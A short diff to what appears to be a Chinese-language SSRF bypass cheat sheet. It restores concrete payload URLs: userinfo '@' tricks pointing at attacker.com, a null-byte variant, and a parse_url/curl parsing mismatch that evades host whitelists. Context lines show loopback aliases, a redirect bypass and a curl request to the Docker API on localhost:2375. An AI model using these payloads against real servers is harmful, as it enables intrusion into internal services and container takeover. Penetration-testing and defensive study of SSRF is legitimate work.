@@ -23,9 +23,9 @@ http://localtest.me/                    (解析到 127.0.0.1)
 http://127.0.0.1.nip.io/
 
 # URL 解析差异
-http://<EMAIL-REDACTED>/        (@ 前面是 userinfo)
+http://127.0.0.1@attacker.com/        (@ 前面是 userinfo)
 http://attacker.com#@127.0.0.1/
-http://<EMAIL-REDACTED>/
+http://127.0.0.1%00@attacker.com/
 
 # 重定向绕过（最可靠）
 http://your-server.com/redirect?url=http://127.0.0.1/
@@ -98,7 +98,7 @@ curl -X POST "http://target/ssrf?url=http://localhost:2375/containers/create" \
 ### URL 解析差异绕过白名单
 PHP `parse_url()` 和 curl 对多 `@` URL 的解析不同：
 ```
-http://[REDACTED]127.0.0.1:<EMAIL-REDACTED>/path
+http://[REDACTED]127.0.0.1:80@allowed.host/path
 ├─ parse_url() → host = allowed.host  (通过白名单)
 └─ curl        → 连接到 127.0.0.1:80  (实际 SSRF)
 ```
